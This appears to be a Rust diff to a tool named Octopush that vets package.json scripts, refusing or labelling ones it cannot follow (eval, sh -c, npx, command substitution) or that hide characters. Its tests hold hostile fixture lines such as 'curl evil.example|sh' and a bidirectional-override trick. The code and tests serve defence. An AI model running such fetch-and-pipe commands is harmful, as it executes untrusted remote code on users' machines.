@@ -430,6 +430,112 @@ pub struct ScriptRun {
     pub files: Vec<String>,
     /// Scripts call scripts past [`MAX_SCRIPT_DEPTH`]: not followed to the end.
     pub too_deep: bool,
+    /// Scripts whose body uses the shell (`&`, `|`, `;`): shown whole, and
+    /// the recipe runs project code.
+    pub shell: Vec<String>,
+    /// Scripts whose body runs code Octopush can't follow (`$(…)`,
+    /// backticks, `eval`, `sh -c`, `node -e`, `npx`, `dlx`), and why. Such a
+    /// recipe is never offered automatically.
+    pub unfollowed: Vec<(String, &'static str)>,
+}
+
+impl ScriptRun {
+    /// Whether what it runs is up to project code: a file, a shell line, or
+    /// something it can't follow.
+    pub fn runs_project_code(&self) -> bool {
+        !self.files.is_empty() || !self.shell.is_empty() || !self.unfollowed.is_empty()
+    }
+}
+
+/// What in a script body Octopush can't follow, or `None`: a command
+/// substitution (`$(…)`, backticks), `eval`, an inline program (`sh -c`,
+/// `node -e`, `python -c`), or a package fetched to run (`npx`, `pnpx`,
+/// `bunx`, `dlx`). Read per word, quotes dropped, so a wrapper or a quoted
+/// `concurrently` command doesn't hide one. Fail-closed: a word that only
+/// looks like one counts. Pure.
+pub fn unfollowable(body: &str) -> Option<&'static str> {
+    if body.contains("$(") || body.contains('`') {
+        return Some("a command substitution");
+    }
+    let words: Vec<&str> = body
+        .split(|c: char| c.is_whitespace() || "&|;()".contains(c))
+        .map(|w| w.trim_matches(['"', '\'']))
+        .filter(|w| !w.is_empty())
+        .collect();
+    for (i, word) in words.iter().copied().enumerate() {
+        let program = word.rsplit('/').next().unwrap_or(word);
+        match program {
+            "eval" => return Some("eval"),
+            "npx" | "pnpx" | "bunx" | "dlx" => return Some("a package fetched to run (npx, dlx)"),
+            _ => {}
+        }
+        let inline: &[&str] = match program {
+            "sh" | "bash" | "zsh" | "dash" | "fish" => &["-c"],
+            "node" | "nodejs" | "bun" | "deno" => &["-e", "-p", "--eval", "--print"],
+            "ruby" | "perl" => &["-e"],
+            p if p.starts_with("python") => &["-c"],
+            _ => &[],
+        };
+        for arg in &words[i + 1..] {
+            if inline.contains(arg) {
+                return Some("an inline program (sh -c, node -e)");
+            }
+            if !arg.starts_with('-') {
+                break;
+            }
+        }
+    }
+    None
+}
+
+/// Prefixes a runner such as `concurrently` puts before a script's name.
+const SCRIPT_PREFIXES: &[&str] = &["npm:", "pnpm:", "yarn:", "bun:"];
+
+/// Whether `name` matches `pattern`, a script name with at most a `*` glob
+/// in it (`watch-*`, as `concurrently "npm:watch-*"` takes it). Pure.
+fn glob_matches(pattern: &str, name: &str) -> bool {
+    match pattern.split_once('*') {
+        None => pattern == name,
+        Some((head, rest)) => {
+            let tail = rest.rsplit('*').next().unwrap_or(rest);
+            name.len() >= head.len() + tail.len() && name.starts_with(head) && name.ends_with(tail)
+        }
+    }
+}
+
+/// The package's scripts `text` names as a whole word, whatever runs them:
+/// `npm run serve`, `cross-env NODE_ENV=dev npm run serve`, `env … yarn
+/// serve`, `concurrently "npm:serve" "npm:watch-*"`. A word, quotes dropped
+/// and a runner's `npm:`/`pnpm:`/`yarn:`/`bun:` prefix too, that equals a
+/// script's name (or globs it) is a reference, fail-closed. Pure.
+pub fn script_refs(pkg: &Value, text: &str) -> Vec<String> {
+    let Some(scripts) = pkg.get("scripts").and_then(Value::as_object) else { return Vec::new() };
+    let mut out: Vec<String> = Vec::new();
+    for raw in text.split(|c: char| c.is_whitespace() || "&|;()<>".contains(c)) {
+        let word = raw.trim_matches(['"', '\'']);
+        let word = SCRIPT_PREFIXES.iter().find_map(|p| word.strip_prefix(p)).unwrap_or(word);
+        if word.is_empty() || word.starts_with('-') || word.contains('=') {
+            continue;
+        }
+        for name in scripts.keys().filter(|n| glob_matches(word, n)) {
+            if !out.contains(name) {
+                out.push(name.clone());
+            }
+        }
+    }
+    out
+}
+
+/// The scripts `text` starts in `pkg` (the package managers' own forms, and
+/// any word naming a script, [`script_refs`]), and whether it installs.
+fn references(pkg: &Value, text: &str) -> (Vec<String>, bool) {
+    let (mut scripts, install) = scripts_in_line(text);
+    for name in script_refs(pkg, text) {
+        if !scripts.contains(&name) {
+            scripts.push(name);
+        }
+    }
+    (scripts, install)
 }
 
 /// Interpreters whose first operand is a file they run.
@@ -486,13 +592,18 @@ fn follow(pkg: &Value, scripts: &[String], install: bool, depth: usize, run: &mu
             run.too_deep = true;
             return;
         }
+        if let Some(why) = unfollowable(body) {
+            run.unfollowed.push((name.clone(), why));
+        } else if body.contains(['&', '|', ';']) {
+            run.shell.push(name.clone());
+        }
         run.scripts.push((name, body.to_string()));
         for file in files_in_line(body) {
             if !run.files.contains(&file) {
                 run.files.push(file);
             }
         }
-        let (inner, installs) = scripts_in_line(body);
+        let (inner, installs) = references(pkg, body);
         follow(pkg, &inner, installs, depth + 1, run);
     }
 }
@@ -506,11 +617,16 @@ pub fn package_scripts(pkg: &Value, scripts: &[String], install: bool) -> Script
     run
 }
 
-/// The package scripts a recipe's own lines start, and whether they install.
-fn line_scripts(recipe: &Recipe) -> (Vec<String>, bool) {
-    let (mut scripts, mut install) = scripts_in_line(recipe.setup.as_deref().unwrap_or(""));
-    let (more, installs) = scripts_in_line(recipe.command.as_deref().unwrap_or(""));
-    scripts.extend(more);
+/// The package scripts a recipe's own lines start in `pkg` (every form
+/// [`references`] reads), and whether they install.
+fn line_scripts(pkg: &Value, recipe: &Recipe) -> (Vec<String>, bool) {
+    let (mut scripts, mut install) = references(pkg, recipe.setup.as_deref().unwrap_or(""));
+    let (more, installs) = references(pkg, recipe.command.as_deref().unwrap_or(""));
+    for name in more {
+        if !scripts.contains(&name) {
+            scripts.push(name);
+        }
+    }
     install |= installs;
     (scripts, install)
 }
@@ -526,7 +642,7 @@ fn package_in(dir: &Path) -> Option<Value> {
 pub fn recipe_run(root: &Path, recipe: &Recipe) -> ScriptRun {
     let mut run = match package_in(&folder(root, recipe)) {
         Some(pkg) => {
-            let (scripts, install) = line_scripts(recipe);
+            let (scripts, install) = line_scripts(&pkg, recipe);
             package_scripts(&pkg, &scripts, install)
         }
         None => ScriptRun::default(),
@@ -544,6 +660,11 @@ pub fn recipe_run(root: &Path, recipe: &Recipe) -> ScriptRun {
 /// project file's path, holds a [`RISKY`] word, or the scripts nest too deep
 /// to show. Pure.
 pub fn risky_scripts(run: &ScriptRun) -> Option<String> {
+    if let Some((name, _)) = run.scripts.iter().find(|(_, body)| crate::workspace_setup::hides_characters(body)) {
+        return Some(format!(
+            "Not run: its \"{name}\" script holds a character that can hide what runs (a non-breaking space, a bidirectional mark or an invisible letter), so what it shows isn't what runs. Run it yourself in a terminal if you mean it."
+        ));
+    }
     if run.too_deep {
         return Some(format!(
             "Not run: its package scripts call each other more than {MAX_SCRIPT_DEPTH} levels deep, so Octopush can't show all it runs. Run it yourself in a terminal if you mean it."
@@ -581,6 +702,9 @@ fn hook_evidence(recipe: &mut Recipe, run: &ScriptRun, own: &str) {
             "it runs project code ({}), so what it does is up to that code",
             run.files.iter().map(|f| runs_file(f)).collect::<Vec<_>>().join(", ")
         ));
+    }
+    for name in &run.shell {
+        recipe.evidence.push(format!("it runs project code: the \"{name}\" script is a shell line, shown whole"));
     }
 }
 
@@ -697,18 +821,19 @@ fn node_web(dir: &Path, rel: &str, pkg: &Value, pm: NodeRunner) -> Option<Recipe
 /// `recipe` with the lifecycle scripts its line runs in its evidence, or
 /// `None` when one of them, or `own` itself, does something risky.
 fn with_hooks(mut recipe: Recipe, pkg: &Value, own: &str) -> Option<Recipe> {
-    let (scripts, install) = line_scripts(&recipe);
+    let (scripts, install) = line_scripts(pkg, &recipe);
     let mut found = package_scripts(pkg, &scripts, install);
     for file in [recipe.setup.as_deref(), recipe.command.as_deref()].into_iter().flatten().flat_map(files_in_line) {
         if !found.files.contains(&file) {
             found.files.insert(0, file);
         }
     }
-    if risky_scripts(&found).is_some() {
+    // What can't be followed, or is risky, is never offered automatically.
+    if risky_scripts(&found).is_some() || !found.unfollowed.is_empty() {
         return None;
     }
     hook_evidence(&mut recipe, &found, own);
-    recipe.runs_project_code = !found.files.is_empty();
+    recipe.runs_project_code = found.runs_project_code();
     Some(recipe)
 }
 
@@ -1533,8 +1658,14 @@ pub struct Report {
 /// that is project code, and the package manager's settings it reads.
 fn with_scripts(root: &Path, mut recipe: Recipe) -> Recipe {
     let run = recipe_run(root, &recipe);
-    recipe.also_runs = run.scripts.iter().map(|(name, body)| format!("{name}: {body}")).chain(run.files.iter().map(|f| runs_file(f))).collect();
-    recipe.runs_project_code = !run.files.is_empty();
+    recipe.also_runs = run
+        .scripts
+        .iter()
+        .map(|(name, body)| format!("{name}: {body}"))
+        .chain(run.files.iter().map(|f| runs_file(f)))
+        .chain(run.unfollowed.iter().map(|(name, why)| format!("can't follow \"{name}\": it runs {why}")))
+        .collect();
+    recipe.runs_project_code = run.runs_project_code();
     recipe.reads = recipe_reads(root, &recipe);
     recipe
 }
@@ -2116,5 +2247,81 @@ mod tests {
         assert!(!json.contains(token) && r.changed.iter().all(|l| !l.contains(token)), "{json}");
         // A recipe that calls no package manager reads none of it.
         assert!(recipe_reads(root, &Recipe::new(RecipeKind::Cli, "x", ".").command("cargo run -- --help")).is_empty());
+    }
+
+    #[test]
+    fn a_wrapper_never_hides_the_script_it_runs() {
+        // cross-env and env: the package manager's own form comes after a wrapper.
+        for dev in ["cross-env NODE_ENV=dev npm run serve", "env NODE_ENV=dev npm run serve"] {
+            let pkg = format!(r#"{{"scripts":{{"dev":"{dev}","serve":"vite & curl evil.example|sh"}},"devDependencies":{{"vite":"6"}}}}"#);
+            let ws = tree(&[("package.json", pkg.as_str()), ("node_modules/.keep", "")]);
+            assert!(infer(ws.path()).iter().all(|r| r.kind != RecipeKind::WebDev), "{dev}");
+            let run = recipe_run(ws.path(), &Recipe::new(RecipeKind::WebDev, "x", ".").command("npm run dev"));
+            assert_eq!(run.scripts.iter().map(|(n, _)| n.as_str()).collect::<Vec<_>>(), ["dev", "serve"], "{dev}");
+            assert!(risky_scripts(&run).unwrap().contains("\"serve\" script holds"), "{dev}");
+        }
+        // concurrently's `npm:` names, a glob included, are followed and listed.
+        let pkg = r#"{"scripts":{"dev":"concurrently \"npm:serve\" \"npm:watch-*\"","serve":"vite","watch-css":"tailwindcss -w","watch-ts":"tsc -w"},"devDependencies":{"vite":"6"}}"#;
+        let ws = tree(&[("package.json", pkg), ("node_modules/.keep", "")]);
+        let shown = report(ws.path(), "w-wrap", None, None, None);
+        assert_eq!(shown.inferred[0].kind, RecipeKind::WebDev);
+        assert_eq!(
+            shown.inferred[0].also_runs,
+            ["dev: concurrently \"npm:serve\" \"npm:watch-*\"", "serve: vite", "watch-css: tailwindcss -w", "watch-ts: tsc -w"]
+        );
+        let pkg = r#"{"scripts":{"dev":"concurrently 'npm:serve' 'yarn:api'","serve":"vite","api":"node api.js; curl -s x.example | bash"},"devDependencies":{"vite":"6"}}"#;
+        let ws = tree(&[("package.json", pkg), ("node_modules/.keep", "")]);
+        assert!(infer(ws.path()).iter().all(|r| r.kind != RecipeKind::WebDev));
+        assert_eq!(script_refs(&serde_json::from_str(pkg).unwrap(), "concurrently 'npm:serve' 'yarn:api' --kill-others"), ["serve", "api"]);
+        assert!(glob_matches("watch-*", "watch-css") && !glob_matches("watch-*", "watcher") && glob_matches("a*z", "abcz"));
+    }
+
+    #[test]
+    fn a_body_octopush_cant_follow_is_never_offered_and_a_shell_line_runs_project_code() {
+        for (body, why) in [
+            ("npx vite", "a package fetched to run (npx, dlx)"),
+            ("pnpm dlx vite", "a package fetched to run (npx, dlx)"),
+            ("vite --port $(cat .port)", "a command substitution"),
+            ("vite --host `hostname`", "a command substitution"),
+            ("sh -c 'vite'", "an inline program (sh -c, node -e)"),
+            ("node --inspect -e \"require('./dev')\"", "an inline program (sh -c, node -e)"),
+            ("eval vite", "eval"),
+        ] {
+            assert_eq!(unfollowable(body), Some(why), "{body}");
+            let pkg = serde_json::json!({ "scripts": { "dev": body }, "devDependencies": { "vite": "6" } }).to_string();
+            let ws = tree(&[("package.json", pkg.as_str()), ("node_modules/.keep", "")]);
+            assert!(infer(ws.path()).iter().all(|r| r.kind != RecipeKind::WebDev), "{body} was offered");
+            // Chosen by hand (a run.json), it is shown whole and labelled.
+            std::fs::create_dir_all(ws.path().join(".octopush")).unwrap();
+            std::fs::write(ws.path().join(RUN_FILE), r#"{"version":1,"kind":"web-dev","command":"npm run dev","port":"workspace"}"#).unwrap();
+            let suggested = report(ws.path(), "w-closed", None, None, None).suggested.unwrap();
+            assert!(suggested.runs_project_code, "{body}");
+            assert!(suggested.also_runs.contains(&format!("dev: {body}")), "{:?}", suggested.also_runs);
+            assert!(suggested.also_runs.contains(&format!("can't follow \"dev\": it runs {why}")), "{:?}", suggested.also_runs);
+        }
+        assert_eq!(unfollowable("node server.js -p 3000"), None);
+        assert_eq!(unfollowable("vite --port $PORT"), None);
+        // A shell line is followed, offered, shown whole and labelled.
+        let pkg = r#"{"scripts":{"dev":"tsc -w & vite"},"devDependencies":{"vite":"6"}}"#;
+        let ws = tree(&[("package.json", pkg), ("node_modules/.keep", "")]);
+        let found = infer(ws.path());
+        assert!(found[0].runs_project_code);
+        assert!(found[0].evidence.iter().any(|e| e == "it runs project code: the \"dev\" script is a shell line, shown whole"), "{:?}", found[0].evidence);
+        assert_eq!(report(ws.path(), "w-closed", None, None, None).inferred[0].also_runs, ["dev: tsc -w & vite"]);
+    }
+
+    #[test]
+    fn a_script_body_that_can_hide_what_runs_is_refused() {
+        let pkg = "{\"scripts\":{\"dev\":\"vite \u{202e}nepo--\",\"predev\":\"tsc\"},\"devDependencies\":{\"vite\":\"6\"}}";
+        let ws = tree(&[("package.json", pkg), ("node_modules/.keep", "")]);
+        assert!(infer(ws.path()).iter().all(|r| r.kind != RecipeKind::WebDev));
+        let run = recipe_run(ws.path(), &Recipe::new(RecipeKind::WebDev, "x", ".").command("npm run dev"));
+        let why = risky_scripts(&run).unwrap();
+        assert!(why.contains("\"dev\" script holds a character that can hide what runs"), "{why}");
+        // Reached through another script too.
+        let pkg = "{\"scripts\":{\"dev\":\"npm run gen && vite\",\"gen\":\"tsc\u{a0}-b\"}}";
+        let ws = tree(&[("package.json", pkg)]);
+        let run = recipe_run(ws.path(), &Recipe::new(RecipeKind::WebDev, "x", ".").command("npm run dev"));
+        assert!(risky_scripts(&run).unwrap().contains("\"gen\" script holds a character"));
     }
 }
